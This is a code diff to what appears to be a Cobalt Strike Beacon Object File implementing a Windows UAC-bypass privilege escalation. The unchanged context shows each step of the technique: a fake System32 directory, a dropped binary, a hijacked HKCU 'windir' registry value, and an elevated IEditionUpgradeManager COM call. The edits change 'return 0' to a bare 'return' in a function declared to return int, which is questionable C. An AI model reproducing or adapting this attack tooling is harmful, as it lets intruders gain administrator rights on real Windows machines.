@@ -185,7 +185,7 @@ int go(char * args, unsigned long length) {
     BOOL test = KERNEL32$CreateDirectoryA(tempSystem32, NULL);
     if (test == 0 && KERNEL32$GetLastError() != 183) {
         BeaconPrintf(CALLBACK_ERROR, "Error creating new System32 directory\n");
-        return 0;
+        return;
     } else {
         BeaconPrintf(CALLBACK_OUTPUT, "Successfully created new System32 directory\n");
     }
@@ -207,19 +207,19 @@ int go(char * args, unsigned long length) {
     if (hFile == INVALID_HANDLE_VALUE) 
     { 
         BeaconPrintf(CALLBACK_OUTPUT, "Unable to open file \"%s\" for write.\n", targetBinLocation);
-        return 0;
+        return;
     }
     bErrorFlag = KERNEL32$WriteFile(hFile, DataBuffer, dwBytesToWrite, &dwBytesWritten, NULL);
     if (FALSE == bErrorFlag)
     {
         BeaconPrintf(CALLBACK_OUTPUT, "Unable to write to file.\n");
-        return 0;
+        return;
     }
     else {
         if (dwBytesWritten != dwBytesToWrite)
         {
             BeaconPrintf(CALLBACK_OUTPUT, "Error: dwBytesWritten != dwBytesToWrite\n");
-            return 0;
+            return;
         }
         else
         {
@@ -236,7 +236,7 @@ int go(char * args, unsigned long length) {
     LSTATUS regStatus = ADVAPI32$RegSetValueExA(windirKey, "windir", 0, REG_SZ, tempPath, MSVCRT$strlen(tempPath));
     if (regStatus != 0) {
         BeaconPrintf(CALLBACK_ERROR, "Error setting windir registry key!: %d\n", regStatus);
-        return 0;
+        return;
     } else {
         BeaconPrintf(CALLBACK_OUTPUT, "Successfully modified HKCU:Environment\\windir registry key!\n");
     }
@@ -284,7 +284,7 @@ int go(char * args, unsigned long length) {
             bop.cbStruct = sizeof(bop);
             bop.dwClassContext = CLSCTX_LOCAL_SERVER;
 
-            hr = OLE32$CoGetObject(szBuffer, (BIND_OPTS *)&bop, &IID_IEditionUpgradeManager, (void**)&Manager);
+            hr = OLE32$CoGetObject(szBuffer, (BIND_OPTS *)&bop, &IID_IEditionUpgradeManager, &Manager);
 
             if (SUCCEEDED(hr)) {
                 Data[0] = 2;
@@ -333,6 +333,6 @@ int go(char * args, unsigned long length) {
         BeaconPrintf(CALLBACK_ERROR, "Failed to delete folder %s: %d\n", tempSystem32, KERNEL32$GetLastError());
     }
 
-    return 0;
+    return;
 
 }
